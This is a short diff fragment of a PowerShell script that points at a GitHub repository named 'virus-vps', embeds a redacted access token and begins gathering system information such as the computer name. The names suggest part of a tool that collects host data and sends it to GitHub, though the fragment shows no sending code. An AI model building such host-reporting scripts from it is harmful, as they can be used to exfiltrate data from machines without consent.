@@ -3,7 +3,7 @@
 $OWNER = "phkong2134-sudo"
 $REPO = "virus-vps"
 $API = "https://api.github.com/repos/$OWNER/$REPO"
-$TOKEN = "YOUR_GITHUB_TOKEN"  # Add your GitHub token here
+$TOKEN = "[REDACTED]"
 
 # Gather system info
 $hostname = $env:COMPUTERNAME
